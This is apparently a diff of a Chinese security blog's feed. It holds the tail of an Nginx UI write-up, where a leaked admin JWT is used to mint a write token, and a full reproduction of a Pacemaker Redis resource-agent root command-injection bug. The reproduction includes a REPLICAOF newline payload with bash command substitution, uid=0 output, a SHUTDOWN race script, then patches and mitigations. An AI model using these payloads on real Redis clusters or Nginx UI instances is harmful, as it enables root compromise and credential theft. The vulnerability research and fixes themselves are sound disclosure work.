-<figure class="highlight json"><table><tr><td class="code"><pre><span class="line">&#123;<span class="attr">&quot;name&quot;</span>: <span class="string">&quot;repro-dns&quot;</span>, <span class="attr">&quot;provider&quot;</span>: <span class="string">&quot;Cloudflare&quot;</span>, <span class="attr">&quot;provider_code&quot;</span>: <span class="string">&quot;cloudflare&quot;</span>, <span class="attr">&quot;configuration&quot;</span>: &#123;<span class="attr">&quot;credentials&quot;</span>: &#123;<span class="attr">&quot;api_token&quot;</span>: <span class="string">&quot;CF-REP-TOKEN-9f8e7d6c5b4a&quot;</span>&#125;, <span class="attr">&quot;additional&quot;</span>: &#123;&#125;&#125;&#125;</span><br></pre></td></tr></table></figure>
-<h2 id="apilogin-的响应体里有管理员-jwt"><a class="anchor" href="#apilogin-的响应体里有管理员-jwt">#</a> /api/login 的响应体里有管理员 JWT</h2>
-<p>回放列表里还有一条  <code>POST /api/login</code> 。它的  <code>req_body</code>  是加密后的  <code>encrypted_params</code> ，翻不出东西；但  <code>resp_body</code>  是登录接口的完整响应：</p>
-<figure class="highlight json"><table><tr><td class="code"><pre><span class="line">&#123;<span class="attr">&quot;message&quot;</span>:<span class="string">&quot;ok&quot;</span>,<span class="attr">&quot;code&quot;</span>:<span class="number">200</span>,<span class="attr">&quot;token&quot;</span>:<span class="string">&quot;eyJhbG...WhYM&quot;</span>&#125;</span><br></pre></td></tr></table></figure>
-<p>这是  <code>internal/user/user.go</code>  第 210 行  <code>generateJWT</code>  签出来的登录 token， <code>ExpiredTime</code>  是 24 小时（同文件第 17 行）。把它塞进 Authorization 头，就能以管理员身份调接口：</p>
-<figure class="highlight"><table><tr><td class="code"><pre><span class="line"><span class="keyword">POST</span> <span class="string">/api/service_tokens</span> HTTP/1.1</span><br><span class="line"><span class="attribute">Host</span>: 127.0.0.1:19000</span><br><span class="line"><span class="attribute">Authorization</span>: Bearer eyJhbG...WhYM</span><br><span class="line"></span><br><span class="line">&#123;&quot;name&quot;:&quot;stolen-write&quot;,&quot;scopes&quot;:[&quot;api:write&quot;]&#125;</span><br><span class="line"></span><br><span class="line">HTTP/1.1 <span class="number">201</span> Created</span><br><span class="line">&#123;&quot;id&quot;:&quot;JdRMOLWY4N3RqPny&quot;,&quot;name&quot;:&quot;stolen-write&quot;,&quot;scopes&quot;:[&quot;api:write&quot;],&quot;creator_id&quot;:1,&quot;created_at&quot;:&quot;2026-12-30T04:26:04.16208681+08:00&quot;,&quot;token&quot;:&quot;nui_pat_JdRMOL...WIU&quot;&#125;</span><br></pre></td></tr></table></figure>
-<p>这里不能用只读 token 直接调  <code>/api/service_tokens</code> ，它在  <code>serviceTokenInteractivePaths</code>  表里，只允许登录用户；但回放里那条 login trace 给的正是一个登录用户 token。</p>
-<p>为什么 login 没被脱敏？2.5.3 的  <code>api/audit/middleware.go</code>  第 49 到 78 行的  <code>sanitizeAuditLog</code>  只做三件事：把  <code>Authorization</code>  和  <code>X-Node-Secret</code>  两个 header 换成  <code>[REDACTED]</code> ；把 URL 里的  <code>node_secret</code>  query 换掉；handler 显式调过  <code>MarkSensitiveRequest</code>  或  <code>MarkSensitiveResponse</code>  的，把 body 换成一句占位符。整棵源码树里调过这两个函数的只有  <code>api/cluster/node.go</code> （97、148、274 行）、 <code>api/cluster/node_auth.go</code> （65 行）和  <code>mcp/service_tokens.go</code> （78、92 行），登录路径不在其中。</p>
-<p>回放是全局的： <code>MonitorHub</code>  只有一个实例，谁的请求都进同一个环形缓冲。只读 token 不需要知道管理员什么时候登录，翻一遍历史就能找到那条 login 记录。顺带一提， <code>req_header</code>  里的  <code>Cookie</code>  也没有脱敏， <code>_nginx_ui_secure_session</code>  的值原样躺在里面；这个 cookie 是短 token 接口的会话绑定，单独用处不大，但它说明白名单式的脱敏漏了哪些头。</p>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798577312453-4s6kl-fig2_chain.png?v=1" alt="从只读 token 到管理员的三段数据" /></p>
-<h2 id="300-的改法"><a class="anchor" href="#300-的改法">#</a> 3.0.0 的改法</h2>
-<p>修复在 3.0.0，两个提交都在 2026 年 11 月 5 日，对应 GHSA-r7jh-phfh-fm3q（CVE-2026-161188）。</p>
-<p><code>d29d549d04</code>  把 debug 包从 router 里摘掉， <code>router/routers.go</code>  第 122 到 125 行留了一段注释，说 cosy 的 debug monitor 故意不再 import 或挂载，因为前端从来不用它。同一次提交新增  <code>api/audit/sensitive.go</code> ，里面是一张按「方法 + gin 路由模板」索引的表，75 条（ <code>POST /api/users</code> 、 <code>POST /api/dns_credentials</code> 、 <code>POST /api/settings</code> 、证书、通知、备份、集群节点、插件设置等），每条标注脱敏 request 还是 response；表外还有按字段名判断的规则， <code>password</code> 、 <code>secret</code> 、 <code>token</code> 、 <code>apikey</code> 、 <code>privatekey</code>  这些词整词出现就换成  <code>[REDACTED]</code> 。 <code>sanitizeAuditLog</code>  改成按名字处理 header 和 query， <code>session_logs</code>  跟着一起换掉。</p>
-<p>脱敏是不是真的执行，还要看有没有人读这份审计。 <code>api/audit/middleware.go</code>  第 115 行的  <code>auditSinkConfigured</code>  判断  <code>logger.GetMonitorReporter() != nil || SLSSettings.Enable()</code> ，第 119 行的  <code>hasAuditSink</code>  用它；没有 sink 的时候，快照和脱敏一起跳过（第 207 行直接 return）。3.0.0 摘掉 debug 包之后，默认配置下 reporter 是 nil、SLS 也没开，脱敏代码在那套环境里不跑；而在 2.5.3 里，那个 reporter 正是 cosy/debug 的  <code>init()</code>  注册的，sink 本身就是那份请求回放。所以想在 3.0.0 上看到脱敏后的审计条目，得先配一个 sink（比如把 SLS 打开）。</p>
-<p>那张 75 条的路由表是人工维护的。 <code>router/audit_sensitive_routes_test.go</code>  只断言表里每一条路由都还能在注册表里找到（路由改名不会悄悄掉出脱敏），不会反过来检查所有带凭据的路由都在表里；新加的路由不在表里，就只能指望字段名规则兜底。</p>
-<p><code>e9c97f2e47</code>  补的是并发下的问题。cosy 的审计 goroutine 在 handler 返回之后才跑，这时 gin 已经把 context 交给下一个请求了；原来的 sanitizer 从活着的 context 里读路由、URL、header 和标记位，高并发时 A 请求的 body 可能套着 B 请求的规则，把本该脱敏的凭据留下来。现在 handler 结束时先拷一份快照（路由模板、URL、header、敏感标记、用户），按 request_id 交给 goroutine。</p>
-<p>在 3.0.0 上把同样的步骤走一遍， <code>/api/debug/requests</code>  直接 404：</p>
-<figure class="highlight"><table><tr><td class="code"><pre><span class="line"><span class="keyword">GET</span> <span class="string">/api/debug/requests?history=true&amp;limit=20</span> HTTP/1.1</span><br><span class="line"><span class="attribute">Host</span>: 127.0.0.1:19001</span><br><span class="line"><span class="attribute">Authorization</span>: Bearer ***</span><br><span class="line"></span><br><span class="line">HTTP/1.1 <span class="number">404</span> Not Found</span><br><span class="line">&#123;&quot;message&quot;:&quot;not found&quot;&#125;</span><br></pre></td></tr></table></figure>
-<p>这个修复没有回补到 2.x 分支： <code>git tag --contains d29d549d04</code>  从 v3.0.0 开始。</p>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798577318207-5nx24-fig3_compare.png?v=1" alt="2.5.3 与 3.0.0 的差别" /></p>
-<h2 id="升级前先做的两件事"><a class="anchor" href="#升级前先做的两件事">#</a> 升级前先做的两件事</h2>
-<p>能升 3.0.0 就升。升不了就在反向代理层把  <code>/api/debug</code>  整个 deny 掉，并把所有  <code>api:read</code>  token 收回；这个版本里「读回放」和「看审计」是同一份权限，只读 token 的信任边界就是整个实例的凭据。</p>
-<p>升完还要轮换：只读 token 存在期间，管理员提交过的用户密码、DNS 凭据、S3 key、通知 token 都应当成已经泄露，因为那份回放不只在内存里，配了 SLS 的话，审计日志里也有一份同样的 body。</p>
-]]></content>
-      <categories>
-        <category>计算机科学</category>
-      </categories>
-      <tags>
-        <tag>漏洞复现</tag>
-        <tag>CVE-2026-161188</tag>
-        <tag>Nginx UI</tag>
-        <tag>cosy</tag>
       </tags>
   </entry>
   <entry>
@@ -4136,8 +4136,8 @@
         <category>计算机科学</category>
       </categories>
       <tags>
-        <tag>漏洞复现</tag>
         <tag>RCE</tag>
+        <tag>漏洞复现</tag>
         <tag>漏洞分析</tag>
         <tag>沙箱逃逸</tag>
         <tag>Node.js</tag>
@@ -4490,6 +4490,142 @@
       </tags>
   </entry>
   <entry>
+    <title>Pacemaker 的 Redis 资源代理把 INFO 里的值当成了 bash 算术式</title>
+    <url>/2026/12/30/pacemaker-redis-ra-cve-2026-162399-info-newline-bash-arithmetic-root/</url>
+    <content><![CDATA[<h2 id="pacemaker-的-redis-资源代理把-info-里的值当成了-bash-算术式"><a class="anchor" href="#pacemaker-的-redis-资源代理把-info-里的值当成了-bash-算术式">#</a> Pacemaker 的 Redis 资源代理把 INFO 里的值当成了 bash 算术式</h2>
+<p>12 月 30 日，Red Hat 披露了 CVE-2026-162399（CVSS 3.1 9.8，CWE-78）：Pacemaker 用来管理 Redis / Valkey 的 resource-agents redis 资源代理「不安全地处理被管理服务器的 INFO 响应」，客户端可以借此在集群节点上以 root 执行任意命令。公告只给了这一句，RHEL 9/10 的修复状态是 Fix deferred，bugzilla 2609109 里没有附件也没有补丁，公开渠道看不到任何分析。我把 Debian 13 仓库里的 resource-agents 1:4.16.0-3+deb13u2 解包，对着 782 行的  <code>/usr/lib/ocf/resource.d/heartbeat/redis</code> ，再配上 Redis 8.0.2 在本机搭了个只走回环与 unix socket 的靶场，把这条链从头读到了  <code>uid=0(root)</code> 。</p>
+<a id="more"></a>
+<p>先把结论摆出来：问题不在 Redis 内核，而在资源代理对 INFO 的信任方式，三层拼起来才成立。</p>
+<ol>
+<li>Redis 的  <code>REPLICAOF</code>  只校验端口，不校验 host 里的控制字符。host 带一个换行， <code>INFO replication</code>  就会把  <code>master_host</code>  原样打成两行，客户端因此能伪造任意一行 INFO。</li>
+<li>资源代理用  <code>while read line; IFS=':' read -r key value; info[$key]=&quot;$value&quot;</code>  逐行收 INFO，不校验键值，后出现的行直接覆盖前面的真值。</li>
+<li>两个地方把 INFO 的值送进了 bash 算术： <code>calculate_score()</code>  的  <code>perf_score=$(( perf_score + connected_clients ))</code> ，以及 start 循环里的  <code>(( info[loading] == 0 ))</code> 。bash 在算术上下文里会展开数组下标， <code>a[$(cmd)]</code>  这样的值会把  <code>cmd</code>  执行掉，而资源代理是 Pacemaker 的 lrmd 以 root 拉起来的。</li>
+</ol>
+<p>测试环境：Debian 13（Linux 6.12.115+deb13.1-amd64）、bash 5.2.15、redis 8.0.2、resource-agents 1:4.16.0-3+deb13u2。</p>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798663276609-6ml31-fig1_chain.png" alt="图1：从 REPLICAOF 的一条换行到 root 的四步链" /></p>
+<h2 id="代理到底怎么处理-info-的"><a class="anchor" href="#代理到底怎么处理-info-的">#</a> 代理到底怎么处理 INFO 的</h2>
+<p>先把被「不安全处理」的三段代码摆出来。第一段是 monitor 里的 INFO 解析（第 402~409 行）：</p>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line"><span class="built_in">typeset</span> -A info</span><br><span class="line"><span class="keyword">while</span> <span class="built_in">read</span> line; <span class="keyword">do</span></span><br><span class="line">    [[ <span class="string">&quot;<span class="variable">$line</span>&quot;</span> == <span class="string">&quot;#&quot;</span>* ]] &amp;&amp; <span class="built_in">continue</span></span><br><span class="line">    [[ <span class="string">&quot;<span class="variable">$line</span>&quot;</span> != *<span class="string">&quot;:&quot;</span>* ]] &amp;&amp; <span class="built_in">continue</span></span><br><span class="line">    IFS=<span class="string">&#x27;:&#x27;</span> <span class="built_in">read</span> -r key value &lt;&lt;&lt; <span class="string">&quot;<span class="variable">$line</span>&quot;</span></span><br><span class="line">    info[<span class="variable">$key</span>]=<span class="string">&quot;<span class="variable">$value</span>&quot;</span></span><br><span class="line"><span class="keyword">done</span> &lt; &lt;(redis_client info)</span><br><span class="line"><span class="keyword">if</span> [[ -z <span class="string">&quot;<span class="variable">$&#123;info[role]&#125;</span>&quot;</span> ]]; <span class="keyword">then</span></span><br><span class="line">    ocf_log err <span class="string">&quot;monitor: Could not get role from ...&quot;</span></span><br><span class="line">    <span class="built_in">return</span> <span class="variable">$OCF_ERR_GENERIC</span></span><br><span class="line"><span class="keyword">fi</span></span><br></pre></td></tr></table></figure>
+<p>第二段是 calculate_score（第 315~337 行），monitor 在  <code>ocf_is_ms</code>  为真、且  <code>crm_master -G</code>  拿不到 promotion score 时会调它：</p>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">calculate_score()</span><br><span class="line">&#123;</span><br><span class="line">    perf_score=<span class="string">&quot;<span class="variable">$1</span>&quot;</span></span><br><span class="line">    connected_clients=<span class="string">&quot;<span class="variable">$2</span>&quot;</span></span><br><span class="line">    ...</span><br><span class="line">    <span class="keyword">if</span> [[ -z <span class="string">&quot;<span class="variable">$perf_score</span>&quot;</span> ]]; <span class="keyword">then</span></span><br><span class="line">        <span class="keyword">if</span> [[ <span class="string">&quot;<span class="subst">$(last_known_master)</span>&quot;</span> == <span class="string">&quot;<span class="variable">$NODENAME</span>&quot;</span> ]]; <span class="keyword">then</span></span><br><span class="line">            perf_score=1000</span><br><span class="line">        <span class="keyword">else</span></span><br><span class="line">            perf_score=1</span><br><span class="line">        <span class="keyword">fi</span></span><br><span class="line">    <span class="keyword">fi</span></span><br><span class="line">    perf_score=$(( perf_score + connected_clients ))</span><br><span class="line">    <span class="built_in">echo</span> <span class="string">&quot;<span class="variable">$perf_score</span>&quot;</span></span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+<p>调用点在 monitor 里（第 414~423 行）：</p>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line"><span class="keyword">if</span> ocf_is_ms; <span class="keyword">then</span></span><br><span class="line">    score=<span class="string">&quot;<span class="subst">$(crm_master_reboot -G --quiet 2&gt;/dev/null)</span>&quot;</span></span><br><span class="line">    <span class="keyword">if</span> [[ -z <span class="string">&quot;<span class="variable">$score</span>&quot;</span> ]]; <span class="keyword">then</span></span><br><span class="line">        score=$(calculate_score <span class="string">&quot;<span class="variable">$&#123;info[slave_priority]&#125;</span>&quot;</span> <span class="string">&quot;<span class="variable">$&#123;info[connected_clients]&#125;</span>&quot;</span>)</span><br><span class="line">        set_score <span class="string">&quot;<span class="variable">$score</span>&quot;</span></span><br><span class="line">    <span class="keyword">fi</span></span><br></pre></td></tr></table></figure>
+<p>第三段是 start 里的等待循环（第 521~533 行），每次 start 都会跑：</p>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line"><span class="keyword">while</span> <span class="literal">true</span>; <span class="keyword">do</span></span><br><span class="line">    <span class="built_in">typeset</span> -A info</span><br><span class="line">    <span class="keyword">while</span> <span class="built_in">read</span> line; <span class="keyword">do</span></span><br><span class="line">        [[ <span class="string">&quot;<span class="variable">$line</span>&quot;</span> == <span class="string">&quot;#&quot;</span>* ]] &amp;&amp; <span class="built_in">continue</span></span><br><span class="line">        [[ <span class="string">&quot;<span class="variable">$line</span>&quot;</span> != *<span class="string">&quot;:&quot;</span>* ]] &amp;&amp; <span class="built_in">continue</span></span><br><span class="line">        IFS=<span class="string">&#x27;:&#x27;</span> <span class="built_in">read</span> -r key value &lt;&lt;&lt; <span class="string">&quot;<span class="variable">$line</span>&quot;</span></span><br><span class="line">        info[<span class="variable">$key</span>]=<span class="string">&quot;<span class="variable">$value</span>&quot;</span></span><br><span class="line">    <span class="keyword">done</span> &lt; &lt;(redis_client info)</span><br><span class="line"></span><br><span class="line">    <span class="keyword">if</span> (( info[loading] == 0 )); <span class="keyword">then</span></span><br><span class="line">        <span class="built_in">break</span></span><br><span class="line">    <span class="keyword">elif</span> (( info[loading] == 1 )); <span class="keyword">then</span></span><br><span class="line">        sleep <span class="string">&quot;<span class="variable">$&#123;info[loading_eta_seconds]&#125;</span>&quot;</span></span><br><span class="line">    <span class="keyword">elif</span> pidof $(basename <span class="string">&quot;<span class="variable">$REDIS_SERVER</span>&quot;</span>) &gt;/dev/null; <span class="keyword">then</span></span><br><span class="line">        sleep 1</span><br><span class="line">    <span class="keyword">else</span></span><br><span class="line">        ...</span><br></pre></td></tr></table></figure>
+<div class="note info">
+<p><code>ocf_is_ms()</code>  在 ocf-shellfuncs 第 567 行： <code>OCF_RESKEY_CRM_meta_promotable=true</code>  或者  <code>master_max&gt;0</code>  时为真。也就是说，只有 promotable（ms）的 Redis 资源才会走到 calculate_score；非 ms 资源只剩 start 循环那一条路。实测把  <code>PROMOTABLE=false</code>  塞给 monitor，注入后确实不执行。</p>
+</div>
+<h2 id="坑一replicaof-的-host-可以带换行info-行是客户端能写的"><a class="anchor" href="#坑一replicaof-的-host-可以带换行info-行是客户端能写的">#</a> 坑一：REPLICAOF 的 host 可以带换行，INFO 行是客户端能写的</h2>
+<p>Redis 的  <code>replicaofCommand()</code>  对端口做了范围校验，对 host 只做了「非空」和「和当前一样就跳过」的判断，然后  <code>replicationSetMaster(c-&gt;argv[1]-&gt;ptr, port)</code>  直接  <code>sdsnew(ip)</code> 。 <code>INFO replication</code>  里  <code>master_host</code>  用  <code>%s</code>  打印，于是 host 里的换行会原样变成新的 INFO 行：</p>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">$ redis-cli -s /opt/ra-lab/run/redis.sock \</span><br><span class="line">    REPLICAOF $<span class="string">&#x27;foo\nconnected_clients:a[$(id&gt;/opt/ra-lab/pwned.txt)]&#x27;</span> 6379</span><br><span class="line">OK</span><br><span class="line">$ redis-cli -s /opt/ra-lab/run/redis.sock info | sed -n <span class="string">&#x27;/# Replication/,+5p&#x27;</span> | cat -A</span><br><span class="line"><span class="comment"># Replication$</span></span><br><span class="line">role:slave$</span><br><span class="line">master_host:foo$</span><br><span class="line">connected_clients:a[$(id&gt;/opt/ra-lab/pwned.txt)]$</span><br><span class="line">master_port:6379$</span><br><span class="line">master_link_status:down$</span><br></pre></td></tr></table></figure>
+<p><code>INFO</code>  的段落顺序决定了注入行能盖掉谁。Redis 8.0.2 实测的行号：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">29:# Clients</span><br><span class="line">30:connected_clients:1</span><br><span class="line">100:# Persistence</span><br><span class="line">101:loading:0</span><br><span class="line">200:# Replication</span><br><span class="line">201:role:slave</span><br><span class="line">202:master_host:foo</span><br><span class="line">203:connected_clients:a[$(id&gt;/opt/ra-lab/pwned.txt)]</span><br><span class="line">213:slave_priority:100</span><br></pre></td></tr></table></figure>
+<p>注入行落在第 203 行，也就是 Replication 段里、 <code>master_host</code>  的正下方。排在它前面的真值（第 30 行的 connected_clients、第 101 行的 loading）会被覆盖；排在它后面的真行（第 213 行的 slave_priority）会把同名注入行再盖回去。我一开始想当然地拿  <code>slave_priority</code>  当注入点（它直接进  <code>calculate_score</code>  的  <code>$1</code> ，看着最顺手），结果 monitor 跑完什么都没发生：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">203:slave_priority:a[$(id&gt;/opt/ra-lab/pwned_H.txt)]</span><br><span class="line">213:slave_priority:100</span><br><span class="line">monitor rc=0</span><br><span class="line">pwned_H: (none)</span><br></pre></td></tr></table></figure>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798663281580-uxvt4-fig2_order.png" alt="图2：INFO 行顺序与覆盖关系" /></p>
+<div class="note warning">
+<p>注入点要挑 INFO 里排在 Replication 段之前的字段（connected_clients、loading）。slave_priority、master_port、master_link_status 都排在 master_host 后面，同名注入行会被真值覆盖，白忙一场。</p>
+</div>
+<p>顺带一个副作用： <code>REPLICAOF</code>  之后再  <code>CONFIG REWRITE</code> ，Redis 会把带换行的 host 原样写进配置文件：</p>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">$ redis-cli -s /opt/ra-lab/run/redis.sock CONFIG REWRITE</span><br><span class="line">OK</span><br><span class="line">$ tail -4 /opt/ra-lab/redis.conf</span><br><span class="line">latency-tracking-info-percentiles 50 99 99.9</span><br><span class="line">replicaof foo</span><br><span class="line">connected_clients:1 6379</span><br><span class="line">user default on nopass sanitize-payload ~* &amp;* +@all</span><br><span class="line">$ redis-server /opt/ra-lab/redis.conf</span><br><span class="line">*** FATAL CONFIG FILE ERROR (Redis 8.0.2) ***</span><br><span class="line">Reading the configuration file, at line 15</span><br><span class="line">&gt;&gt;&gt; <span class="string">&#x27;replicaof foo&#x27;</span></span><br><span class="line">wrong number of arguments</span><br></pre></td></tr></table></figure>
+<p>也就是说，这条路能把注入持久化进配置，代价是下次启动直接起不来；拿来做重启后的持久化不现实，但「一个客户端把集群节点的 Redis 配置写坏」本身也是个值得记一笔的副作用。Valkey 8.1.13 的 release notes 里有一条「CONFIG REWRITE now quotes the replicaof host」，而 Redis 8.12.2 的  <code>replicaofCommand</code>  源码里仍然没有 host 控制字符校验。</p>
+<h2 id="坑二bash-的算术上下文会把字符串当表达式求值"><a class="anchor" href="#坑二bash-的算术上下文会把字符串当表达式求值">#</a> 坑二：bash 的算术上下文会把字符串当表达式求值</h2>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">$ bash -c <span class="string">&#x27;perf_score=100; connected_clients=&quot;a[$(id&gt;/opt/ra-lab/bash_repro.txt)]&quot;; echo $(( perf_score + connected_clients ))&#x27;</span></span><br><span class="line">bash: line 1: a[]: bad array subscript</span><br><span class="line">bash: line 1: a[]: bad array subscript</span><br><span class="line">100</span><br><span class="line">$ cat /opt/ra-lab/bash_repro.txt</span><br><span class="line">uid=0(root) gid=0(root) groups=0(root)</span><br></pre></td></tr></table></figure>
+<p><code>$(( ))</code>  拿到变量值后，会把它当算术表达式重新解析； <code>a[...]</code>  是数组下标，bash 展开下标时会做命令替换，于是  <code>$(id&gt;...)</code>  先被执行，剩下的  <code>a[]</code>  报一句 bad array subscript，最后表达式算出来还是 100。命令跑没跑，只看那行报错就够了。</p>
+<p><code>(( info[loading] == 0 ))</code>  更有意思：坏下标求值之后，这个条件返回真，start 循环直接  <code>break</code> 。所以  <code>loading</code>  这条路径的 payload 只会执行一次，随后代理会认为「加载完了」，继续往下走。</p>
+<h2 id="端到端monitor-路径"><a class="anchor" href="#端到端monitor-路径">#</a> 端到端：monitor 路径</h2>
+<p>靶场里用一个二十来行的  <code>crm_master</code>  桩模拟 Pacemaker 的 promotion score 属性（ <code>-G</code>  读、 <code>-v</code>  写、 <code>-D</code>  删，状态存一个文件），其余全是 Debian 13 的 resource-agents 原版代理和 Redis 8.0.2，环境变量按 Pacemaker 拉起资源代理的方式给（ <code>OCF_RESKEY_CRM_meta_promotable=true</code> 、 <code>OCF_RESOURCE_INSTANCE=redis</code>  等）。</p>
+<p>先把 score 删掉、注入 connected_clients，再跑 monitor：</p>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">$ rm -f /opt/ra-lab/<span class="built_in">log</span>/score.txt /opt/ra-lab/pwned.txt</span><br><span class="line">$ /opt/ra-lab/run_agent.sh monitor; <span class="built_in">echo</span> <span class="string">&quot;monitor rc=$?&quot;</span></span><br><span class="line">monitor rc=0</span><br><span class="line">$ cat /opt/ra-lab/pwned.txt</span><br><span class="line">uid=0(root) gid=0(root) groups=0(root)</span><br><span class="line">$ cat /opt/ra-lab/<span class="built_in">log</span>/score.txt</span><br><span class="line">100</span><br></pre></td></tr></table></figure>
+<p>score 为空 → 进  <code>calculate_score</code>  → 100 加上那个  <code>a[$(...)]</code>  的下标求值 →  <code>id</code>  以 root 跑完，score 被写成 100。接着看 score 非空的情况：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">（保持注入行不变，score 已经是 100）</span><br><span class="line">$ rm -f /opt/ra-lab/pwned.txt</span><br><span class="line">$ /opt/ra-lab/run_agent.sh monitor; echo &quot;monitor rc=$?&quot;</span><br><span class="line">monitor rc=0</span><br><span class="line">pwned.txt: (none)  score=100</span><br></pre></td></tr></table></figure>
+<p>再跑一次 stop（ <code>redis_stop()</code>  里有两处  <code>crm_master_reboot -D</code> ，第 570、581 行），score 被删掉，重启 Redis、重新注入、monitor：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">stop rc=0  score=(deleted)</span><br><span class="line">monitor rc=0</span><br><span class="line">pwned_G: uid=0(root) gid=0(root) groups=0(root)  score=100</span><br></pre></td></tr></table></figure>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798663286160-is9k0-fig3_score.png" alt="图3：score 属性与两条触发路径" /></p>
+<p>所以 monitor 这条路的触发条件很明确： <code>ocf_is_ms</code>  为真，并且  <code>crm_master -G</code>  返回空。后者出现在新资源第一次 monitor、节点重启后（ <code>-l reboot</code>  属性过期）、以及任何一次 stop/start 之后（stop 会  <code>-D</code> ）。非 promotable 的资源（ <code>PROMOTABLE=false</code> ）实测不执行：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">monitor rc=0</span><br><span class="line">pwned_I: (none)  score=(none)</span><br></pre></td></tr></table></figure>
+<h2 id="攻击窗口不用等shutdown-一下start-循环-1010-赢"><a class="anchor" href="#攻击窗口不用等shutdown-一下start-循环-1010-赢">#</a> 攻击窗口不用等：SHUTDOWN 一下，start 循环 10/10 赢</h2>
+<p>start 循环那条路根本不看 score，它只需要「代理读 INFO 的那一刻，INFO 里已经有注入行」。攻击者自己就能造这个时刻：</p>
+<ol>
+<li>向 Redis 发  <code>SHUTDOWN NOSAVE</code> ；</li>
+<li>Pacemaker 的 monitor 拿到  <code>OCF_NOT_RUNNING</code> （7），按恢复流程重新 start；</li>
+<li><code>redis_start()</code>  拉起  <code>redis-server --daemonize yes</code>  后立刻进入 INFO 轮询循环；</li>
+<li>攻击者提前开好的连接循环在 unix socket 一出现就发  <code>REPLICAOF ... loading:a[$(cmd)]</code> ，赶在代理第一次  <code>redis-cli info</code>  之前把注入行写进 INFO；</li>
+<li><code>(( info[loading] == 0 ))</code>  求值，payload 以 root 执行，随后 break。</li>
+</ol>
+<p>先验证 start 循环的 sink（用一个包装脚本在 redis 起来后立刻注入  <code>loading:</code> ，模拟攻击者抢进窗口）：</p>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">$ OCF_RESKEY_bin=/opt/ra-lab/bin/redis-server-inject timeout 4 /opt/ra-lab/run_agent.sh start</span><br><span class="line">$ wc -l /opt/ra-lab/pwned_start.txt</span><br><span class="line">1 /opt/ra-lab/pwned_start.txt</span><br><span class="line">$ cat /opt/ra-lab/pwned_start.txt</span><br><span class="line">uid=0(root) gid=0(root) groups=0(root)</span><br></pre></td></tr></table></figure>
+<p>再用一条持续重连的 Python 客户端（连上 unix socket 就发 REPLICAOF，失败立刻重试，不做 fork/exec）跑真正的竞态。score 始终保持 100，不删：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">trial  1: WIN tries=346</span><br><span class="line">trial  2: WIN tries=363</span><br><span class="line">trial  3: WIN tries=454</span><br><span class="line">trial  4: WIN tries=280</span><br><span class="line">trial  5: WIN tries=265</span><br><span class="line">trial  6: WIN tries=383</span><br><span class="line">trial  7: WIN tries=294</span><br><span class="line">trial  8: WIN tries=419</span><br><span class="line">trial  9: WIN tries=325</span><br><span class="line">trial 10: WIN tries=309</span><br><span class="line">TOTAL 10/10</span><br></pre></td></tr></table></figure>
+<p>换 5 次单独测延迟：从第一次连上到 payload 落盘 37.5~51.0 ms，平均 43.3 ms。作为对照，score 为空时 monitor 那条路的竞态（注入 connected_clients）也是 10/10，每次 997~1243 次尝试，延迟 131.4~165.5 ms。两条路的差别只是窗口位置：start 循环在 redis 刚起来时（约 40 ms 窗口），monitor 在 demote / 最终 monitor 里（约 150 ms）。</p>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798663303333-64ikp-fig4_race.png" alt="图4：竞态延迟实测" /></p>
+<div class="note danger">
+<p>资源代理是 Pacemaker 的 lrmd 以 root 拉起的；攻击者只是 Redis 的一个客户端。默认配置没有 requirepass 时，default 用户  <code>+@all</code> ， <code>REPLICAOF</code> （@admin @slow @dangerous）和  <code>SHUTDOWN</code>  都能发。Red Hat 给的缓解建议是配 requirepass / ACL 或限制端口只允许集群节点访问。在打上补丁前，这两条确实是必须的。</p>
+</div>
+<h2 id="补丁与实测"><a class="anchor" href="#补丁与实测">#</a> 补丁与实测</h2>
+<p>代理侧的修法不用动架构：解析时只收合法 key，算术前把数值字段校验成纯数字，再用  <code>10#</code>  前缀防止空值或八进制把算术搞歪；顺手把  <code>$&#123;info[master_port]&#125;</code>  加引号。</p>
+<figure class="highlight diff"><table><tr><td class="code"><pre><span class="line"><span class="comment">--- a/heartbeat/redis</span></span><br><span class="line"><span class="comment">+++ b/heartbeat/redis</span></span><br><span class="line">@@ monitor 解析循环</span><br><span class="line">         IFS=&#x27;:&#x27; read -r key value &lt;&lt;&lt; &quot;$line&quot;</span><br><span class="line"><span class="addition">+        [[ &quot;$key&quot; =~ ^[A-Za-z_][A-Za-z0-9_]*$ ]] || continue</span></span><br><span class="line">         info[$key]=&quot;$value&quot;</span><br><span class="line">@@ calculate_score</span><br><span class="line"><span class="deletion">-    perf_score=$(( perf_score + connected_clients ))</span></span><br><span class="line"><span class="addition">+    [[ &quot;$perf_score&quot; =~ ^[0-9]+$ ]] || perf_score=0</span></span><br><span class="line"><span class="addition">+    [[ &quot;$connected_clients&quot; =~ ^[0-9]+$ ]] || connected_clients=0</span></span><br><span class="line"><span class="addition">+    perf_score=$(( 10#$perf_score + 10#$connected_clients ))</span></span><br><span class="line">@@</span><br><span class="line"><span class="deletion">-                    master_name=$(port_to_redis_node $&#123;info[master_port]&#125;)</span></span><br><span class="line"><span class="addition">+                    master_name=$(port_to_redis_node &quot;$&#123;info[master_port]&#125;&quot;)</span></span><br><span class="line">@@ start 解析循环</span><br><span class="line">             IFS=&#x27;:&#x27; read -r key value &lt;&lt;&lt; 